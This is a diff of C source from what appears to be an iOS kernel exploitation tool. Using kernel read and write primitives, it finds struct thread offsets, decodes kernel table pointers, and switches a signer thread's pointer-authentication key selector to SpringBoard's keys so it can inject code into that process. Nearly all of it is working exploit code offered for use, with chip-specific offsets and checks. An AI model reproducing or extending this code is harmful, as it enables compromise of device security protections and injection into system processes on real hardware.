@@ -74,7 +74,13 @@ static int kw(const char *what, uint64_t a, uint64_t v) { g_writes++; int e = fc
 // a message instead of a read of a wild address, which would panic.
 static uint64_t g_task;
 static int kp_ok(uint64_t p) { return p && !(p & 7) && ((p >> 40) & 0xffff) == ((g_task >> 40) & 0xffff); }
-static uint64_t tbl_decode(uint64_t v) { v = fc_strip(v); return (v & 0x400000000000ull) ? (v & ~0x1full) : ((v & 0xFFFFBFFFFFFFC000ull) | 0x400000000000ull); }
+// A kalloc array pointer (is_table) keeps its size in its low bits and its kind in one address bit, the one below
+// the sign bits: bit 46 on kernels with 47-bit addresses, bit 38 with 39-bit ones. Bit set: an element of a zone,
+// size class in the low 5 bits. Bit clear: whole pages, page count in the low 14 bits, and the bit belongs back in.
+static uint64_t tbl_decode(uint64_t v) {
+    uint64_t kind = fc_kernel_39bit() ? 0x4000000000ull : 0x400000000000ull; v = fc_strip(v);
+    return (v & kind) ? (v & ~0x1full) : ((v & ~(kind | 0x3fffull)) | kind);
+}
 // Kernel address of the port behind a name of this app. The entry table is reallocated whenever it grows, and reading
 // freed memory panics (MTE): the table pointer is read again after the entry and must not have moved. Used once.
 static uint64_t port_of(mach_port_name_t name) {
@@ -353,8 +359,8 @@ int inject_bootstrap(void) { int r = -1; pthread_t t; if (pthread_create(&t, NUL
 // ---------------- injection offsets, found on the device ----------------
 // Nine fields have had the same value on every 27.0 kernel looked at (7 kernels, A13 ... M5) and are checked by the
 // reads of the bootstrap before anything is written (see INJECT_OFFSETS.md): they are defaults here. The fields of
-// struct thread behind machine.jop_pid move from chip to chip (0x408 ... 0x428 for t_tro), always together:
-//     ctid = t_tro + 0xd8 (thread_id is the word before it), mutex = t_tro + 0x20, mach_exc_info = t_tro - 0x60.
+// struct thread behind machine.jop_pid move from chip to chip (0x408 ... 0x428 for t_tro), together:
+//     mutex = t_tro + 0x20, mach_exc_info = t_tro - 0x60, ctid = t_tro + 0xd8 (0xd0 on A13; thread_id is the word before it).
 // So: read this app's newest kernel thread (0x600 bytes; the thread zone element is >= 0x780 everywhere), find one of
 // this app's own thread ids in it, and check the four neighbours that can be checked:
 //     list link before t_tro ends at the task's queue head, *t_tro points back to the thread, the state byte before
@@ -380,7 +386,19 @@ static int inj_discover(void) {
         L(@"[INJ] offsets: %d own thread ids (first 0x%llx); small words in the thread:%@", ntid, ntid ? tids[0] : 0, m); }
     CHECK(nx == 1, "offsets: thread id found %d times in the first thread", nx);
     if (kr(g_task, kb, KW)) return -1;
-    uint32_t ctid = X + 8, tro = ctid - 0xd8, mtx = tro + 0x20, exc = tro - 0x60; uint64_t lk[2], trop, e3[3]; memcpy(lk, tb + tro - 0x10, 16); memcpy(&trop, tb + tro, 8); memcpy(e3, tb + exc, 24);
+    // t_tro is looked for, not computed from ctid: the distance between the two is 0xd8 on most kernels and 0xd0 on
+    // A13 (t_tro 0x408 there). It is the one word that follows a list link ending at the task's queue head and
+    // points to a thread_ro whose first word points back to this thread.
+    uint32_t ctid = X + 8, tro = 0; int ntro = 0;
+    for (uint32_t o = 0x380; o + 8 <= ctid && o + 8 <= TW; o += 8) {
+        uint64_t prev, cand; memcpy(&prev, tb + o - 8, 8); memcpy(&cand, tb + o, 8);
+        if (((prev ^ head) << 8) != 0 || !kp_ok(cand)) continue;
+        uint64_t back[3]; if (kr(cand, back, 0x18) || ((back[0] ^ th) & 0xffffffffffull)) continue;
+        if (!ntro++) tro = o;
+    }
+    CHECK(ntro == 1, "offsets: t_tro found %d times below ctid (0x%x)", ntro, ctid);
+    CHECK(ctid - tro == 0xd8 || ctid - tro == 0xd0, "offsets: ctid (0x%x) and t_tro (0x%x) are 0x%x apart, a distance not seen before", ctid, tro, ctid - tro);
+    uint32_t mtx = tro + 0x20, exc = tro - 0x60; uint64_t lk[2], trop, e3[3]; memcpy(lk, tb + tro - 0x10, 16); memcpy(&trop, tb + tro, 8); memcpy(e3, tb + exc, 24);
     CHECK(((lk[1] ^ head) << 8) == 0, "offsets: list link before t_tro (0x%x) is 0x%llx / 0x%llx, queue head 0x%llx", tro, lk[0], lk[1], head);
     CHECK((*(uint32_t *)(tb + mtx - 8) >> 24) == 0x07, "offsets: state word before the mutex (0x%x) is 0x%08x", mtx, *(uint32_t *)(tb + mtx - 8));
     CHECK(!e3[0] && !e3[1] && !e3[2], "offsets: mach_exc_info (0x%x) is not zero", exc);
@@ -531,12 +549,17 @@ static int bootstrap_main(void) {
     STEP("own task 0x%llx; SpringBoard task 0x%llx, %d regular threads, key selector 0x%llx", g_task, SBT, nth, jop);
 
     // signer
-    if (!g_nopac) {
+    // An earlier attempt of this run that got past this point left a signer with SpringBoard's keys: it is used again
+    // (a second one would sign the same as the first, which the check below takes for a switch that did not happen).
+    static uint64_t signer_for;
+    if (!g_nopac && signer_for == jop) STEP("signer of the earlier attempt is used again");
+    else if (!g_nopac) {
     pthread_t st; pthread_create(&st, NULL, (void *(*)(void *))rc_signer_entry, (void *)g_sg); usleep(100000);
     uint64_t SG = own_thread(st, NULL), J = SG + O->i_th_jop; CHECK(SG, "signer kernel thread");
     uint64_t own = inj_sign(1, 0x180001000ull, 0x1234);
+    CHECK(own != 0x180001000ull, "this app runs without pointer signing (it was re-signed as plain arm64, or its arm64e CPU subtype was changed): sign the IPA with a tool that keeps both slices of the binary as they are");
     if (kw("signer key selector", J, jop)) return -1;
-    usleep(20000); uint64_t theirs = inj_sign(1, 0x180001000ull, 0x1234); CHECK(theirs && theirs != own, "signer key switch (%llx / %llx)", own, theirs);
+    usleep(20000); uint64_t theirs = inj_sign(1, 0x180001000ull, 0x1234); CHECK(theirs && theirs != own, "signer key switch (%llx / %llx)", own, theirs); signer_for = jop;
     }
     g_pump_sign = sign_fn;
 
